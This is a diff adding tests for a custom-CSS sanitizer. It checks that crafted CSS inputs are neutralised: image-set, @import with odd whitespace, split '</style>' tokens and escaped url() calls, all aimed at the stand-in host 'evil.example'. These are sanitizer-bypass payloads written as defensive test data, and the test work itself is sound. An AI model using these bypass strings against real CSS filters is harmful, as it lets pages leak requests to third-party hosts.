@@ -94,6 +94,7 @@ const {
   parseHexColor,
   contrastRatio,
   toShikiThemeRegistration,
+  isSafeCssVariable,
   sanitizeCustomCss,
   CURATED_OPENVSX_THEMES,
   searchOpenVsxThemes,
@@ -344,6 +345,33 @@ test("Custom CSS sanitizer blocks @import, external url(), javascript:, expressi
     const styles = sanitizeCustomCss("</st".repeat(depth) + "</style>" + "yle>".repeat(depth));
     assert.doesNotMatch(styles.css, /<\/\s*style/i, `</style> nested ${depth} deep`);
   }
+  // Each of these made Chrome ask another site for a file.
+  const image = "data:image/png;base64,iVBORw0KGgo=";
+  const host = "http://evil.example";
+  for (const input of [
+    `*{--u:"${host}";background-image:image-set("${image}" 2x, var(--u) 1x)}`,
+    `*{background-image:image-set("${image}" 2x, "/\\\n/evil.example" 1x)}`,
+    `*{background-image:-webkit-image-set("${image}" 2x, "/\t/evil.example/\u2028" 1x)}`,
+    `@import\r"${host}/css";`,
+    `@import\\d "${host}/css";`,
+    `*{background-image:u</st@import ;yle>rl(${host})}`,
+    `*{background-image:u</st@imp</st@imp</st@import ;yle>ort ;yle>ort ;yle>rl(${host})}`,
+    `a{content:"\n}\n*{background-image:u\\${"5c ".repeat(128)}72 l(${host})}`,
+  ]) {
+    const once = sanitizeCustomCss(input);
+    for (const css of [once.css, sanitizeCustomCss(once.css).css]) {
+      assert.doesNotMatch(css, /@import|(?:url|u\\72 l)\(http|image-set\(/i, JSON.stringify(input));
+    }
+    assert.equal(once.ok, false, JSON.stringify(input));
+  }
+  const images = `a{background:image-set("${image}" 1x, url('${image}') 2x)}`;
+  assert.deepEqual(sanitizeCustomCss(images).css, images.replace(`url('${image}')`, `url('${image}')`), "data images stay");
+  for (const value of [`image-set("${host}" 1x)`, `u\\72l(${host})`, `src("${host}")`]) assert.equal(isSafeCssVariable("--bg-app", value), false, value);
+  for (const value of ["#fff", "linear-gradient(90deg, rgb(0 0 0 / 40%), var(--accent))", "color-mix(in oklab, red 20%, white)"]) assert.equal(isSafeCssVariable("--bg-app", value), true, value);
+  const slow = performance.now();
+  sanitizeCustomCss("@import".repeat(14_000) + "\r");
+  assert.ok(performance.now() - slow < 2_000);
+
   // A few ordinary rules beside each other are not nesting.
   const flat = sanitizeCustomCss('@import "a.css";\n'.repeat(40) + ".ok { color: #22c55e; }");
   assert.equal(flat.css, ".ok { color: #22c55e; }");
